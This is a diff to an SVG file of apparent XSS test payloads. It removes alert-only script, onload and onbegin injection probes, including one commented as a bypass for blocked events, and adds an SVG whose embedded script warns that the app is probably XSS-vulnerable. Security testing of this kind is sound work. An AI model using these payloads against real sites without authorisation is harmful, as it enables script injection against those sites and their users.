@@ -1,9 +1,9 @@
-<svg xmlns="http://w3.org" viewBox="0 0 100 100">
-  <script>alert(document.domain)</script>
+
+<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
+
+<svg version="1.1" baseProfile="full" xmlns="http://www.w3.org/2000/svg">
+   <polygon id="triangle" points="0,0 0,50 50,0" fill="#009900" stroke="#004400"/>
+   <script type="text/javascript">
+      alert('This app is probably vulnerable to XSS attacks!');
+   </script>
 </svg>
-
-<!-- Event handler payload (useful for inline injection) -->
-<svg onload="alert(1)">
-
-<!-- Animation event bypass (often used when standard events are blocked) -->
-<svg><animatetransform onbegin="alert(1)">
